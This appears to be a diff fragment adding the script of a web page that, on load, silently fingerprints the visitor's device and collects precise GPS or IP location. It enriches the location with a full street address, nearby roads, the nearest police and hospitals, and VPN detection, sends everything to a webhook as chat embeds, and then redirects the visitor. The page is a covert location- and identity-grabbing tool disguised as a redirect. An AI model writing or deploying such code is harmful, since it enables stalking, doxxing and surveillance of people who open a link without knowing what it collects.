+        ip: null, isp: null, org: null, asn: null,
+        countryCode: null, timezone: device.timezone,
+      };
+    } else {
+      const ip = await getIPLocation();
+      if (ip) {
+        locSource = "IP";
+        locData = {
+          lat: ip.lat, lon: ip.lon,
+          accuracy: null, altitude: null, altitudeAccuracy: null,
+          heading: null, speed: null, timestamp: null,
+          isGPS: false,
+          ip: ip.ip, isp: ip.isp, org: ip.org, asn: ip.asn,
+          countryCode: ip.countryCode, timezone: ip.timezone,
+        };
+      }
+    }
+
+    const now = new Date();
+
+    // ============================================
+    // EMBED 1 — DEVICE INFO (22 field)
+    // ============================================
+    const deviceEmbed = {
+      title: "📱 Device Info",
+      color: 0x5865F2,
+      timestamp: now.toISOString(),
+      fields: [
+        { name: "📱 Device", value: `${device.brand} ${device.model}`, inline: true },
+        { name: "💻 OS", value: `${device.os} ${device.osVersion}`.trim(), inline: true },
+        { name: "🌐 Browser", value: `${device.browser} ${device.browserVersion}`.trim(), inline: true },
+        { name: "🔧 Platform", value: device.platform, inline: true },
+        { name: "🏢 Vendor", value: device.vendor, inline: true },
+        { name: "🎮 GPU", value: `${device.gpu} | ${device.gpuVendor}`, inline: false },
+        { name: "🔢 WebGL", value: device.webglVersion, inline: true },
+        { name: "🖼️ Canvas Hash", value: device.canvasHash, inline: true },
+        { name: "🔊 Audio Hash", value: device.audioHash, inline: true },
+        { name: "🆔 Hardware ID", value: device.hardwareId, inline: true },
+        { name: "⚙️ Hardware", value: `Cores: ${device.cores} | RAM: ${device.memory} | Touch: ${device.touchPoints}`, inline: false },
+        { name: "🖥️ Screen", value: `${device.screen} | Viewport: ${device.viewport} | DPR ${device.pixelRatio} | ${device.orientation}`, inline: false },
+        { name: "🖱️ Input", value: `Pointer: ${device.pointerType} | Mode: ${device.darkMode}`, inline: true },
+        { name: "📶 Network", value: device.network ? `${device.network.type} | ↓${device.network.downlink} | RTT ${device.network.rtt}` : "-", inline: true },
+        { name: "🔋 Battery", value: device.battery ? `${device.battery.level} ${device.battery.charging ? "(charging)" : ""}` : "-", inline: true },
+        { name: "💾 Storage", value: device.storage ? `Quota: ${device.storage.quota} | Used: ${device.storage.usage}` : "-", inline: true },
+        { name: "🌍 Language", value: device.language, inline: true },
+        { name: "🕐 Timezone", value: `${device.timezone} (${device.timezoneOffset})`, inline: true },
+        { name: "🔒 Flags", value: `Cookies: ${device.cookiesEnabled} | Online: ${device.online} | DNT: ${device.doNotTrack} | Webdriver: ${device.webdriver}`, inline: false },
+        { name: "🔗 Page", value: device.pageUrl, inline: false },
+        { name: "↩️ Referrer", value: device.referrer, inline: false },
+        { name: "🧭 User Agent", value: device.userAgent, inline: false },
+      ],
+      footer: { text: "Device Fingerprint • Auto" }
+    };
+
+    // ============================================
+    // EMBED 2 — LOCATION INFO (≤22 field)
+    // ============================================
+    let locEmbed = null;
+
+    if (locData && isFinite(locData.lat) && isFinite(locData.lon)) {
+      const lat = locData.lat;
+      const lon = locData.lon;
+
+      const [nominatim, nearby, roads, emergency, elevation, weather, sunTimes] = await Promise.all([
+        nominatimReverse(lat, lon),
+        overpassNearby(lat, lon, 150),
+        overpassNearestRoad(lat, lon, 200),
+        overpassEmergency(lat, lon, 2500),
+        getElevation(lat, lon),
+        getWeather(lat, lon),
+        getSunTimes(lat, lon),
+      ]);
+
+      const a = nominatim?.address || {};
+      const named = nominatim?.namedetails || {};
+      const extra = nominatim?.extratags || {};
+
+      let poiList = [];
+      if (nearby?.elements) {
+        poiList = nearby.elements
+          .filter(e => e.tags && (e.tags.name || e.tags.amenity || e.tags.shop || e.tags.highway))
+          .slice(0, 10)
+          .map(e => {
+            const t = e.tags;
+            return t.name || t.amenity || t.shop || t.highway || "?";
+          });
+      }
+
+      let roadList = [];
+      if (roads?.length) {
+        roadList = roads
+          .filter(e => e.tags?.name)
+          .map(e => e.tags.name)
+          .filter((v, i, arr) => arr.indexOf(v) === i)
+          .slice(0, 6);
+      }
+
+      const nearest = parseNearest(emergency?.elements, lat, lon);
+
+      const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+      const osmLink  = `https://www.openstreetmap.org/?mlat=${lat}&mlon=${lon}#map=18/${lat}/${lon}`;
+
+      const dms = toDMS(lat, lon);
+      const utm = toUTM(lat, lon);
+      const plusCode = toPlusCode(lat, lon, 10);
+      const geohash = toGeohash(lat, lon, 10);
+
+      const neighborhood = a.neighbourhood || a.suburb || a.village || a.hamlet || a.quarter || "-";
+      const district = a.city_district || a.district || a.county || "-";
+      const cityTown = a.city || a.town || a.municipality || a.village || "-";
+      const stateRegion = a.state || a.region || a.state_district || "-";
+      const postalCode = a.postcode || "-";
+      const countryCode = a.country_code?.toUpperCase() || locData.countryCode || "-";
+
+      let accuracyText = "-";
+      if (locData.isGPS && locData.accuracy != null) {
+        accuracyText = `±${Math.round(locData.accuracy)} m (GPS)`;
+      } else if (!locData.isGPS) {
+        accuracyText = "±city (IP-based)";
+      }
+
+      let altitudeText = "-";
+      if (locData.isGPS && locData.altitude != null) {
+        altitudeText = `${Math.round(locData.altitude)} m (GPS)`;
+      } else if (elevation != null) {
+        altitudeText = `${Math.round(elevation)} m`;
+      }
+
+      const groundElevText = elevation != null ? `${Math.round(elevation)} m` : "-";
+      const fullAddress = nominatim?.display_name || "-";
+
+      let gpsTimeText = "-";
+      if (locData.isGPS && locData.timestamp) {
+        try {
+          gpsTimeText = new Date(locData.timestamp).toLocaleString("id-ID");
+        } catch {}
+      }
+
+      const vpnFlags = detectVPN(device, {
+        timezone: locData.timezone || "-",
+        isp: locData.isp,
+        org: locData.org,
+        countryCode: countryCode,
+      });
+      const vpnText = vpnFlags.length > 0 ? "⚠️ " + vpnFlags.join(" | ") : "✅ No mismatch";
+
+      const weatherText = weather
+        ? `${weather.condition} | ${weather.temp} | 💧${weather.humidity} | 💨${weather.wind}`
+        : "-";
+
+      const sunText = sunTimes
+        ? `🌅 ${sunTimes.sunrise} | 🌇 ${sunTimes.sunset} | ⏱️ ${sunTimes.dayLength}`
+        : "-";
+
+      const nearestEntries = [];
+      const labels = {
+        hospital: "🏥", police: "🚓", fire_station: "🚒", school: "🏫",
+        place_of_worship: "🕌", atm: "🏧", fuel: "⛽", bus_stop: "🚌",
+        station: "🚆", aerodrome: "✈️",
+      };
+      for (const [k, label] of Object.entries(labels)) {
+        if (nearest[k]) {
+          nearestEntries.push(`${label} ${nearest[k].name} (${nearest[k].dist}m)`);
+        }
+      }
+      const nearestText = nearestEntries.length > 0 ? nearestEntries.join("\n") : "-";
+
+      const detail = [
+        a.road && `🛣️ Road: ${a.road}`,
+        a.house_number && `🏠 No: ${a.house_number}`,
+        a.village && `🏘️ Village: ${a.village}`,
+        a.suburb && `🏘️ Suburb: ${a.suburb}`,
+        a.city_district && `🏙️ City District: ${a.city_district}`,
+        a.city && `🏙️ City: ${a.city}`,
+        a.town && `🏙️ Town: ${a.town}`,
+        a.county && `🗺️ County: ${a.county}`,
+        a.state && `🌏 State: ${a.state}`,
+        a.postcode && `📮 Postcode: ${a.postcode}`,
+        a.country && `🌐 Country: ${a.country}`,
+        named["name:en"] && `🏷️ Name (EN): ${named["name:en"]}`,
+        extra.wikipedia && `📖 Wiki: ${extra.wikipedia}`,
+        extra.population && `👥 Population: ${extra.population}`,
+      ].filter(Boolean).join("\n");
+
+      locEmbed = {
+        title: "📍 Location Info",
+        color: 0x5865F2,
+        timestamp: now.toISOString(),
+        url: osmLink,
+        description: `🗺️ **[Google Maps](${mapsLink})** • **[OpenStreetMap](${osmLink})** • **[Overpass](${overpassViewerLink(lat, lon)})**`,
+        fields: [
+          { name: "📡 Source", value: locSource, inline: true },
+          { name: "🕐 Time", value: now.toLocaleString("id-ID"), inline: true },
+          { name: "🛰️ GPS Timestamp", value: gpsTimeText, inline: true },
+          { name: "🌐 IP", value: locData.ip || "-", inline: true },
+          { name: "🏢 ISP / Org", value: `${locData.isp || "-"}${locData.org && locData.org !== locData.isp ? " | " + locData.org : ""}`, inline: false },
+          { name: "🔢 ASN", value: locData.asn || "-", inline: true },
+          { name: "🌐 Country Code", value: countryCode, inline: true },
+          { name: "🛡️ VPN / Proxy", value: vpnText, inline: false },
+
+          { name: "🏠 Full Address", value: fullAddress, inline: false },
+          { name: "📮 Postal Code", value: postalCode, inline: true },
+          { name: "🏘️ Neighborhood", value: neighborhood, inline: true },
+          { name: "🏙️ District", value: district, inline: true },
+          { name: "🌆 City / Town", value: cityTown, inline: true },
+          { name: "🌏 State / Region", value: stateRegion, inline: true },
+          { name: "🌐 Country", value: a.country || "-", inline: true },
+
+          { name: "📍 Latitude", value: lat.toFixed(7), inline: true },
+          { name: "📍 Longitude", value: lon.toFixed(7), inline: true },
+          { name: "🎯 Accuracy", value: accuracyText, inline: true },
+          { name: "🧭 DMS", value: dms, inline: false },
+          { name: "📐 UTM", value: utm, inline: false },
+          { name: "🔲 Plus Code", value: plusCode, inline: true },
+          { name: "🌐 Geohash", value: geohash, inline: true },
+
+          { name: "⛰️ Altitude", value: altitudeText, inline: true },
+          { name: "🏔️ Ground Elevation", value: groundElevText, inline: true },
+
+          { name: "🌤️ Weather", value: weatherText, inline: false },
+          { name: "☀️ Sun Times", value: sunText, inline: false },
+        ],
+        footer: { text: `Location • ${locSource} • Auto` }
+      };
+
+      if (detail && locEmbed.fields.length < 22) {
+        locEmbed.fields.push({ name: "📋 Address Detail", value: detail, inline: false });
+      }
+      if (nearestText !== "-" && locEmbed.fields.length < 22) {
+        locEmbed.fields.push({ name: "🚨 Nearest Services (2.5km)", value: nearestText, inline: false });
+      }
+      if (roadList.length && locEmbed.fields.length < 22) {
+        locEmbed.fields.push({ name: "🛣️ Nearest Roads", value: roadList.map(r => `• ${r}`).join("\n"), inline: false });
+      }
+      if (poiList.length && locEmbed.fields.length < 22) {
+        locEmbed.fields.push({ name: "📍 Nearby POI (±150m)", value: poiList.map(p => `• ${p}`).join("\n"), inline: false });
+      }
+    }
+
+    // ============================================
+    // SEND — 1 embed per request
+    // ============================================
+    let result = { ok: true };
+
+    console.log(`[main] sending device embed (${deviceEmbed.fields.length} fields)`);
+    const r1 = await sendEmbed(deviceEmbed);
+    if (!r1.ok) {
+      result = r1;
+    } else {
+      await new Promise(res => setTimeout(res, 800));
+      if (locEmbed) {
+        console.log(`[main] sending location embed (${locEmbed.fields.length} fields)`);
+        const r2 = await sendEmbed(locEmbed);
+        if (!r2.ok) result = r2;
+      }
+    }
+
+    if (result.ok) {
+      box.classList.add("done");
+      titleEl.textContent = "Done";
+      msgEl.textContent = "Redirecting...";
+      setTimeout(() => { window.location.href = REDIRECT_URL; }, 600);
+    } else {
+      box.classList.add("error");
+      titleEl.textContent = "Webhook Error";
+      msgEl.textContent = result.error;
+      console.error("[main] FAILED:", result.error);
+      setTimeout(() => { window.location.href = REDIRECT_URL; }, 4000);
+    }
+  } catch (err) {
+    console.error("[main] CRASH:", err);
+    box.classList.add("error");
+    titleEl.textContent = "Error";
+    msgEl.textContent = err.message || "Unknown error";
+    setTimeout(() => { window.location.href = REDIRECT_URL; }, 2000);
+  }
+})();
+</script>
+</body>
+</html>
